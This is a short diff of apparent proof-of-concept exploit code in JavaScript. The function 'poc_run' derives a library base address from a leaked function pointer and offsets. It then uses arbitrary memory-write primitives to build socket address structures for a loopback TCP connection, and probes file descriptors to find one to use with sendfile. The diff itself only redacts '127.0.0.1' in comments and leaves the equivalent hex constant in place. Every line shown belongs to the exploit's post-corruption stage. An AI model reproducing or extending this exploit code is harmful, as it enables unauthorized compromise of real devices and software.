@@ -1,5 +1,5 @@
 // TCP with getsockname + fd fingerprinting.
-// bind 127.0.0.1:0 -> listen -> getsockname into a shared sockaddr -> connect.
+// bind <redacted-ip>:0 -> listen -> getsockname into a shared sockaddr -> connect.
 // fstat 5..9 into 0x100 buffers to find a regular file for sendfile.
 function poc_run() {
   const lkbase = Number(native_context.targets.errno_fn) - OFFSETS.lk_errno;
@@ -8,7 +8,7 @@ function poc_run() {
   const saBind = malloc(16);
   write8(saBind + 0, 16); write8(saBind + 1, 2);
   write8(saBind + 2, 0); write8(saBind + 3, 0);      // port 0 = kernel picks
-  write32(saBind + 4, 0x0100007f);                   // 127.0.0.1
+  write32(saBind + 4, 0x0100007f);                   // <redacted-ip>
 
   const saOut = malloc(16);
   for (let i = 0; i < 16; i++) write8(saOut + i, 0);
